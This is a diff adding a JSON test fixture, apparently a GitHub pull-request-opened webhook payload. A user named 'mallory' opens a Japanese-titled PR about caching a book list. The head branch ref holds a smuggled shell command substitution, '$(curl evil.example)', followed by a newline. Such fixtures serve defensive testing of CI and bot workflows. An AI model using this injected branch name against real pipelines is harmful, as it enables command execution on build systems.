@@ -1,0 +1,58 @@
+{
+  "action": "opened",
+  "number": 13,
+  "pull_request": {
+    "number": 13,
+    "state": "open",
+    "draft": false,
+    "title": "本の一覧をキャッシュする",
+    "body": "fetchBooks にキャッシュを入れました。",
+    "user": {
+      "login": "mallory",
+      "id": 303,
+      "type": "User"
+    },
+    "labels": [],
+    "head": {
+      "sha": "ffffffffffffffffffffffffffffffffffffffff",
+      "ref": "$(curl evil.example)\nmain",
+      "repo": {
+        "full_name": "mallory/sample",
+        "owner": {
+          "login": "mallory",
+          "type": "User"
+        }
+      }
+    },
+    "base": {
+      "sha": "0000000000000000000000000000000000000000",
+      "ref": "main",
+      "repo": {
+        "full_name": "alice/sample",
+        "owner": {
+          "login": "alice",
+          "type": "User"
+        }
+      }
+    },
+    "html_url": "https://github.com/alice/sample/pull/12"
+  },
+  "repository": {
+    "id": 1,
+    "name": "sample",
+    "full_name": "alice/sample",
+    "private": false,
+    "owner": {
+      "login": "alice",
+      "id": 101,
+      "type": "User"
+    },
+    "html_url": "https://github.com/alice/sample",
+    "default_branch": "main"
+  },
+  "sender": {
+    "login": "mallory",
+    "id": 303,
+    "type": "User"
+  }
+}
